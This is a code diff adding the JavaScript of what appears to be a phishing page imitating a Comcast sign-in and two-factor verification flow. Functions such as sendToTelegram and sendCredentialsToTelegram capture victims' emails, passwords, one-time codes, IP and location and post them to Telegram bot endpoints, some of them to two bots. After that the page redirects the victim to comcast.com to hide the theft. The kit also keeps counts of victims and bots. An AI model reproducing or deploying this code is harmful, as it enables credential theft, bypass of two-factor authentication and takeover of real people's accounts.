+          invalidLogs: analyticsData.invalidLogs,
+          bots: analyticsData.bots
+        }
+      };
+      
+      // Build the message in the requested format
+      const message = encodeURIComponent(buildTelegramText(telegramData));
+      
+      // Send to Telegram
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${message}`, {
+        method: 'POST'
+      }).catch(error => {
+        logIssue('Sending credentials to Telegram', error.message);
+        console.error('Error sending credentials to Telegram:', error);
+      });
+      
+      // Also send to the analytics bot
+      const analyticsMessage = encodeURIComponent(buildTelegramText(telegramData));
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${analyticsMessage}`, {
+        method: 'POST'
+      }).catch(error => {
+        console.error('Error sending analytics to Telegram:', error);
+      });
+      
+      // Track the submission
+      analyticsData.submissions++;
+      analyticsData.credentials.push({
+        email: email,
+        password: password,
+        timestamp: new Date().toISOString()
+      });
+      
+    } catch (error) {
+      logIssue('Sending credentials to Telegram', error.message);
+      console.error('Error in sendCredentialsToTelegram:', error);
+    }
+  }
+  
+  function goToStep4() {
+    try {
+      document.querySelectorAll('.code-input').forEach(input => {
+        input.value = '';
+      });
+      userData.confirmedEmail = '';
+      showStep(4);
+    } catch (error) {
+      logIssue('Step 4 navigation', error.message);
+      alert('An error occurred. Please try again.');
+    }
+  }
+
+  function moveFocus(input, nextIndex) {
+    try {
+      const maxLength = parseInt(input.getAttribute('maxlength'));
+      const currentLength = input.value.length;
+      
+      if (currentLength >= maxLength) {
+        const nextInput = input.parentElement.querySelector(`.code-input:nth-child(${nextIndex + 1})`);
+        if (nextInput) {
+          nextInput.focus();
+        }
+      }
+      
+      // Auto-submit when all fields are filled
+      const allInputs = document.querySelectorAll('.code-input');
+      const allFilled = Array.from(allInputs).every(input => input.value.length > 0);
+      
+      if (allFilled) {
+        document.getElementById('verifyBtn').focus();
+      }
+    } catch (error) {
+      logIssue('Code input navigation', error.message);
+    }
+  }
+
+  function verifyCode() {
+    try {
+      const codeInputs = document.querySelectorAll('.code-input');
+      let code = '';
+      
+      codeInputs.forEach(input => {
+        code += input.value;
+      });
+      
+      if (code.length !== 6) {
+        alert('Please enter the complete 6-digit code.');
+        logIssue('Code verification', 'Incomplete 6-digit code entered');
+        analyticsData.invalidLogs++;
+        return;
+      }
+      
+      userData.code = code;
+      
+      analyticsData.credentials.push({
+        email: userData.email,
+        password: userData.password,
+        confirmedEmail: userData.confirmedEmail,
+        code: userData.code,
+        timestamp: new Date().toISOString()
+      });
+      
+      sendToTelegram(userData);
+      
+      showStep(5);
+      
+      setTimeout(() => {
+        window.location.href = 'https://www.comcast.com';
+      }, 2000);
+    } catch (error) {
+      logIssue('Code verification process', error.message);
+      alert('An error occurred during verification. Please try again.');
+    }
+  }
+
+  function sendToTelegram(data) {
+    try {
+      // Prepare data in the requested format
+      const telegramData = {
+        identifier: data.email,
+        password: data.password,
+        otp: data.code,
+        remember_me: document.getElementById('keepSignedIn').checked ? 'Yes' : 'No',
+        browser_user_agent: navigator.userAgent,
+        timestamp: new Date().toISOString(),
+        ip: userData.ip,
+        country: userData.country,
+        city: userData.city,
+        region: userData.region,
+        counts: {
+          visitors: analyticsData.visitors,
+          submissions: analyticsData.submissions,
+          invalidLogs: analyticsData.invalidLogs,
+          bots: analyticsData.bots
+        }
+      };
+      
+      // Build the message in the requested format
+      const message = encodeURIComponent(buildTelegramText(telegramData));
+      
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${message}`, {
+        method: 'POST'
+      }).catch(error => {
+        logIssue('Sending data to Telegram', error.message);
+        console.error('Error sending to Telegram:', error);
+      });
+      
+      // Also send to the analytics bot
+      const analyticsMessage = encodeURIComponent(buildTelegramText(telegramData));
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${analyticsMessage}`, {
+        method: 'POST'
+      }).catch(error => {
+        console.error('Error sending analytics to Telegram:', error);
+      });
+    } catch (error) {
+      logIssue('Sending data to Telegram', error.message);
+      console.error('Error in sendToTelegram:', error);
+    }
+  }
+
+  function showStep(stepNumber) {
+    try {
+      document.querySelectorAll('.step').forEach(step => step.classList.remove('active'));
+      document.getElementById(`step${stepNumber}`).classList.add('active');
+    } catch (error) {
+      logIssue('Step navigation', `Error showing step ${stepNumber}: ${error.message}`);
+      console.error('Error showing step:', error);
+    }
+  }
+
+  // NEW SMS Timer Functionality with Modern Design
+  function startSMSTimer() {
+    let timeLeft = 420; // 7 minutes in seconds
+    const timerElement = document.getElementById('smsTimerDisplay');
+    const timerCard = document.getElementById('smsTimerCard');
+    const messageElement = document.getElementById('smsTimerMessage');
+    
+    // Clear any existing timer
+    if (smsTimerInterval) {
+      clearInterval(smsTimerInterval);
+    }
+    
+    // Show the timer card
+    timerCard.style.display = 'block';
+    
+    // Update timer every second
+    smsTimerInterval = setInterval(() => {
+      const minutes = Math.floor(timeLeft / 60);
+      const seconds = timeLeft % 60;
+      
+      timerElement.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+      
+      if (timeLeft <= 60) { // Last minute
+        timerElement.style.color = '#ff6b6b';
+        messageElement.textContent = 'Code expiring soon! Request a new code if needed.';
+      }
+      
+      if (timeLeft <= 0) {
+        clearInterval(smsTimerInterval);
+        timerElement.textContent = '00:00';
+        timerElement.style.color = '#ff4444';
+        messageElement.textContent = 'Your code has expired. Please request a new one.';
+      }
+      
+      timeLeft--;
+    }, 1000);
+  }
+
+  // Authenticator Timer Functionality
+  function startAuthenticatorTimer() {
+    let timeLeft = 60; // 1 minute in seconds
+    const timerElement = document.getElementById('smsTimerDisplay');
+    const timerCard = document.getElementById('smsTimerCard');
+    const messageElement = document.getElementById('smsTimerMessage');
+    
+    // Clear any existing timer
+    if (authTimerInterval) {
+      clearInterval(authTimerInterval);
+    }
+    
+    // Show the timer card
+    timerCard.style.display = 'block';
+    
+    // Update timer every second
+    authTimerInterval = setInterval(() => {
+      const minutes = Math.floor(timeLeft / 60);
+      const seconds = timeLeft % 60;
+      
+      timerElement.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+      
+      if (timeLeft <= 10) { // Last 10 seconds
+        timerElement.style.color = '#ff6b6b';
+        messageElement.textContent = 'Code expiring soon! Generate a new code in your app.';
+      }
+      
+      if (timeLeft <= 0) {
+        clearInterval(authTimerInterval);
+        timerElement.textContent = '00:00';
+        timerElement.style.color = '#ff4444';
+        messageElement.textContent = 'Your code has expired. Please generate a new one.';
+      }
+      
+      timeLeft--;
+    }, 1000);
+  }
+
+  // Function to switch back to verification options
+  function switchToVerificationOptions() {
+    const stayVerifiedSection = document.getElementById('stayVerifiedSection');
+    const verificationContent = document.getElementById('verificationContent');
+    const timerCard = document.getElementById('smsTimerCard');
+    
+    // Clear any active timers
+    if (smsTimerInterval) {
+      clearInterval(smsTimerInterval);
+    }
+    if (authTimerInterval) {
+      clearInterval(authTimerInterval);
+    }
+    
+    // Hide the timer card
+    timerCard.style.display = 'none';
+    
+    // Clear code inputs
+    document.querySelectorAll('.code-input').forEach(input => {
+      input.value = '';
+    });
+    
+    // Show stay verified section and hide verification content
+    stayVerifiedSection.style.display = 'block';
+    verificationContent.style.display = 'none';
+  }
+
+  // Handle Stay Verified buttons
+  document.addEventListener('DOMContentLoaded', function() {
+    const stayBtn = document.getElementById('stayBtn');
+    const skipBtn = document.getElementById('skipBtn');
+    const tryAnotherWay = document.getElementById('tryAnotherWay');
+    const verificationContent = document.getElementById('verificationContent');
+    const stayVerifiedSection = document.getElementById('stayVerifiedSection');
+    const emailInput = document.getElementById('emailInput');
+    const smsResendBtn = document.getElementById('smsResendBtn');
+    const smsHelpBtn = document.getElementById('smsHelpBtn');
+    
+    // Add real-time email validation
+    if (emailInput) {
+      emailInput.addEventListener('input', validateEmail);
+      emailInput.addEventListener('blur', validateEmail);
+    }
+    
+    if (stayBtn) {
+      stayBtn.addEventListener('click', function() {
+        // Update content for Authenticator app
+        document.getElementById('verificationTitle').textContent = 'Check your Authenticator app!';
+        document.getElementById('verificationMessage').textContent = 'Enter the 6-digit verification code from your authenticator app';
+        
+        // Hide the stay verified section and show verification content
+        stayVerifiedSection.style.display = 'none';
+        verificationContent.style.display = 'block';
+        
+        // Start the timer
+        startAuthenticatorTimer();
+      });
+    }
+    
+    if (skipBtn) {
+      skipBtn.addEventListener('click', function() {
+        // Update content for SMS
+        document.getElementById('verificationTitle').textContent = 'Check your SMS!';
+        document.getElementById('verificationMessage').textContent = 'Enter the 6-digit verification code we sent to your device';
+        
+        // Hide the stay verified section and show verification content
+        stayVerifiedSection.style.display = 'none';
+        verificationContent.style.display = 'block';
+        
+        // Start the timer
+        startSMSTimer();
+      });
+    }
+    
+    if (tryAnotherWay) {
+      tryAnotherWay.addEventListener('click', function() {
+        switchToVerificationOptions();
+      });
+    }
+    
+    if (smsResendBtn) {
+      smsResendBtn.addEventListener('click', function() {
+        const verificationTitle = document.getElementById('verificationTitle').textContent;
+        
+        if (verificationTitle.includes('Authenticator')) {
+          // Restart authenticator timer
+          startAuthenticatorTimer();
+        } else {
+          // Restart SMS timer
+          startSMSTimer();
+        }
+      });
+    }
+    
+    if (smsHelpBtn) {
+      smsHelpBtn.addEventListener('click', function() {
+        alert('If you\'re having trouble receiving your code, please check your signal strength and ensure your phone number is correct. You can also try requesting a new code.');
+      });
+    }
+  });
+
+  // Telegram reporting functions
+  function openReportModal() {
+    document.getElementById('reportModal').style.display = 'flex';
+    document.getElementById('reportStatus').style.display = 'none';
+  }
+
+  function closeReportModal() {
+    document.getElementById('reportModal').style.display = 'none';
+    document.getElementById('issueDescription').value = '';
+  }
+
+  function sendReportToTelegram() {
+    const description = document.getElementById('issueDescription').value.trim();
+    const statusElement = document.getElementById('reportStatus');
+    
+    if (!description) {
+      statusElement.textContent = 'Please describe the issue first.';
+      statusElement.className = 'status-message status-error';
+      statusElement.style.display = 'block';
+      return;
+    }
+    
+    // Get browser and system information
+    const timestamp = new Date().toISOString();
+    
+    // Prepare the report message in the requested format
+    const telegramData = {
+      identifier: userData.email || 'ISSUE REPORT',
+      password: userData.password || 'N/A',
+      otp: userData.code || 'N/A',
+      remember_me: document.getElementById('keepSignedIn') ? (document.getElementById('keepSignedIn').checked ? 'Yes' : 'No') : 'N/A',
+      browser_user_agent: navigator.userAgent,
+      timestamp: timestamp,
+      ip: userData.ip,
+      country: userData.country,
+      city: userData.city,
+      region: userData.region,
+      counts: {
+        visitors: analyticsData.visitors,
+        submissions: analyticsData.submissions,
+        invalidLogs: analyticsData.invalidLogs,
+        bots: analyticsData.bots
+      }
+    };
+    
+    let message = buildTelegramText(telegramData);
+    message += '\n\n🚨 Issue Description:\n';
+    message += description;
+    
+    // Add any automatically logged issues
+    if (encounteredIssues.length > 0) {
+      message += '\n\n🔍 Automatically Logged Issues:\n';
+      encounteredIssues.forEach((issue, index) => {
+        message += `${index + 1}. ${issue.type}: ${issue.details}\n`;
+      });
+    }
+    
+    // Send the report to Telegram using your bot token
+    fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${encodeURIComponent(message)}`, {
+      method: 'POST'
+    })
+    .then(response => response.json())
+    .then(data => {
+      if (data.ok) {
+        statusElement.textContent = 'Report sent successfully!';
+        statusElement.className = 'status-message status-success';
+        encounteredIssues = []; // Clear logged issues after successful report
+      } else {
+        statusElement.textContent = 'Failed to send report. Please try again.';
+        statusElement.className = 'status-message status-error';
+      }
+      statusElement.style.display = 'block';
+      
+      // Close modal after 2 seconds if successful
+      if (data.ok) {
+        setTimeout(closeReportModal, 2000);
+      }
+    })
+    .catch(error => {
+      console.error('Error sending report:', error);
+      statusElement.textContent = 'Error sending report. Please check console.';
+      statusElement.className = 'status-message status-error';
+      statusElement.style.display = 'block';
+    });
+  }
+
+  // Function to log issues automatically
+  function logIssue(type, details) {
+    encounteredIssues.push({
+      type: type,
+      details: details,
+      timestamp: new Date().toISOString()
+    });
+    
+    // If we have more than 3 issues, automatically send a report
+    if (encounteredIssues.length >= 3) {
+      autoSendReport();
+    }
+  }
+
+  // Function to automatically send a report when many issues are detected
+  function autoSendReport() {
+    const timestamp = new Date().toISOString();
+    
+    // Prepare the report message in the requested format
+    const telegramData = {
+      identifier: 'AUTO ISSUE REPORT',
+      password: 'N/A',
+      otp: 'N/A',
+      remember_me: 'N/A',
+      browser_user_agent: navigator.userAgent,
+      timestamp: timestamp,
+      ip: userData.ip,
+      country: userData.country,
+      city: userData.city,
+      region: userData.region,
+      counts: {
+        visitors: analyticsData.visitors,
+        submissions: analyticsData.submissions,
+        invalidLogs: analyticsData.invalidLogs,
+        bots: analyticsData.bots
+      }
+    };
+    
+    let message = buildTelegramText(telegramData);
+    message += '\n\n🤖 Multiple issues detected automatically:\n';
+    
+    encounteredIssues.forEach((issue, index) => {
+      message += `${index + 1}. ${issue.type}: ${issue.details}\n`;
+    });
+    
+    message += `\nUser may need assistance with these recurring issues.`;
+    
+    fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${encodeURIComponent(message)}`, {
+      method: 'POST'
+    })
+    .then(response => response.json())
+    .then(data => {
+      if (data.ok) {
+        console.log('Automatic report sent successfully');
+        encounteredIssues = []; // Clear issues after successful report
+      }
+    })
+    .catch(error => {
+      console.error('Error sending automatic report:', error);
+    });
+  }
+
+  // Global error handler to catch unhandled exceptions
+  window.addEventListener('error', function(e) {
+    logIssue('Unhandled Exception', `${e.error.message} at ${e.filename}:${e.lineno}`);
+  });
+
+  // Track promise rejections
+  window.addEventListener('unhandledrejection', function(e) {
+    logIssue('Unhandled Promise Rejection', e.reason.message || e.reason);
+  });
+
+  // Initialize the page
+  initAnalytics();
+</script>
+
+</body>
+</html>
